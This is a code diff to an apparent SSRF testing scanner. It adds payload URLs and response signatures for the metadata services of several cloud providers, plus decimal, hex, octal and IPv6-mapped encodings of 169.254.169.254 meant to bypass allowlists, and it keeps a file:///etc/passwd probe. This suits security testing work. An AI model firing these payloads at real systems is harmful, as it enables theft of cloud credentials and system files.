@@ -36,14 +36,37 @@ _URL_HINTS = ("url", "uri", "link", "src", "source", "dest", "redirect", "callba
 # substring of the payload itself (e.g. "meta-data", "computeMetadata"), or a reflected
 # payload would false-positive. The injected payload is stripped from the body before
 # matching as a second safeguard (see _test).
+# AWS IMDS content signature — reused for every alternative IP encoding of 169.254.169.254.
+_AWS_META_RE = re.compile(
+    r"ami-id|instance-id|iam/security-credentials|public-keys/|local-ipv4|reservation-id", re.I)
+
 _PAYLOADS: list[tuple[str, "re.Pattern[str]", str]] = [
     ("http://169.254.169.254/latest/meta-data/",
-     re.compile(r"ami-id|instance-id|iam/security-credentials|public-keys/|local-ipv4|reservation-id",
-                re.I),
+     _AWS_META_RE,
      "AWS instance metadata"),
     ("http://metadata.google.internal/computeMetadata/v1/",
      re.compile(r"service-accounts/|numeric-project-id|attributes/|hostname\b", re.I),
      "GCP instance metadata"),
+    # Other cloud providers (same link-local idea, provider-specific paths/signatures).
+    ("http://169.254.169.254/metadata/v1.json",
+     re.compile(r"\bdroplet_id\b|\"floating_ip\"|\"interfaces\".*\"public\"", re.I),
+     "DigitalOcean droplet metadata"),
+    ("http://169.254.169.254/opc/v1/instance/",
+     re.compile(r"availabilityDomain|compartmentId|ociAdId|canonicalRegionName", re.I),
+     "Oracle OCI instance metadata"),
+    ("http://100.100.100.200/latest/meta-data/",
+     re.compile(r"image-id|region-id|zone-id|instance/instance-type", re.I),
+     "Alibaba Cloud metadata"),
+    ("http://169.254.169.254/metadata/instance?api-version=2021-02-01",
+     re.compile(r"azEnvironment|\bvmId\b|subscriptionId|\"compute\"\s*:", re.I),
+     "Azure instance metadata"),
+    # Link-local bypass encodings — defeat allowlists that only block the literal dotted quad.
+    # All of these resolve to 169.254.169.254 and hit the same AWS IMDS content.
+    ("http://2852039166/latest/meta-data/", _AWS_META_RE, "AWS metadata (decimal-IP bypass)"),
+    ("http://0xA9FEA9FE/latest/meta-data/", _AWS_META_RE, "AWS metadata (hex-IP bypass)"),
+    ("http://0251.0376.0251.0376/latest/meta-data/", _AWS_META_RE, "AWS metadata (octal-IP bypass)"),
+    ("http://[::ffff:169.254.169.254]/latest/meta-data/", _AWS_META_RE,
+     "AWS metadata (IPv6-mapped bypass)"),
     ("file:///etc/passwd",
      re.compile(r"root:.*?:0:0:", re.I),
      "/etc/passwd via file://"),
